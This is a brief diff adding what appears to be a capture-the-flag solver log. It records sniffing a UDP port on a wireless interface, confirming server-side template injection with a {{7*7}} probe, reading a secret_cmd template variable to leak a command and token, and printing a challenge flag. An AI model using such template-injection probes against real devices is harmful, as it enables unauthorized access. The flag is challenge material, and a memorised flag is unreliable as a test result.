@@ -1,0 +1,9 @@
+[enumerate] raw sniffer up on wlan0 (firewall-proof receive)
+[enumerate] live door = udp/4216 (beacon sniff)
+[identify ] SSTI confirmed: {{7*7}} -> 49
+[identify ] context vars: ['device_id', 'uptime', 'clients', 'secret_cmd']
+[ exploit ] {{secret_cmd}} -> cmd='diag_dump' token='e5pmXS'
+---- UART transcript ----
+Diagnostic dump authorized. Flag: esc_2026{ss7i_udp_pivot_3ff2030b412b405a}
+-------------------------
+[  pivot  ] FLAG: esc_2026{ss7i_udp_pivot_3ff2030b412b405a}
